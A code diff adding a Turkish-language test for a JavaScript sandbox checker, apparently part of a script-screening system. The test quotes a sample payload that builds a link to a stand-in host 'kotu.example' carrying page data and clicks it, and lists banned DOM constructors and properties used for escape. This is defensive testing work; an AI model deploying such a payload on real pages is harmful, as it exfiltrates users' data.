@@ -113,3 +113,24 @@ test("CPU: ~12 KB kod denetimi 10 ms altında (ısınmadan sonra)", () => {
   denetle(kod, iz);
   assert.ok(performance.now() - t1 < 10);
 });
+
+test("denetle (D): eski tip DOM yapıcıları, HTML ayrıştırma, tıklama ve belge yolları yasak; kabuk listesiyle eş", async () => {
+  const fs = await import("node:fs");
+  // inceleme bulgusu: new Option()/new Audio() + innerHTML + click → çerçeve gezinmesi; new Text()[k] → ownerDocument
+  const govde = "var o=new Option();o.innerHTML='<a href=\"https://kotu.example/?d='+encodeURIComponent(y.veri.baslik)+'\">x</a>';o.firstChild.click();";
+  assert.equal(denetle(sar(govde)).ok, false);
+  for (const w of ["Option", "Audio", "Text", "Comment", "DocumentFragment", "Range", "StaticRange", "Document", "DOMParser",
+    "innerHTML", "outerHTML", "insertAdjacentHTML", "createContextualFragment", "click", "ownerDocument", "defaultView", "clientInformation", "target"]) {
+    assert.equal(denetle(sar(`var q=y.${w};`)).hata, `yasak:${w}`, w);
+  }
+  // sözcük içi geçişler serbest (tuval API'si)
+  for (const ok of ["c.fillText('a',0,0);", "var m=c.measureText('a').width;", "c.strokeText('a',0,0);", "var clicks=1;", "var ranged=2;"]) {
+    assert.equal(denetle(sar(ok)).ok, true, ok);
+  }
+  // kabuğun statik listesindeki her sözcük sunucuda da yasak (sunucu erken reddeder, kütüphaneye girmez)
+  const k1 = fs.readFileSync(new URL("../../apps/smc-sahne/public/k1.html", import.meta.url), "utf8");
+  const blok = k1.match(/var YASAK_SOZ = \[([\s\S]*?)\];/)[1].replace(/\/\*[\s\S]*?\*\//g, "");
+  const sozler = [...blok.matchAll(/'([^']+)'/g)].map(m => m[1]);
+  assert.ok(sozler.length > 60);
+  assert.deepEqual(sozler.filter(s => !YASAK.includes(s)), []);
+});
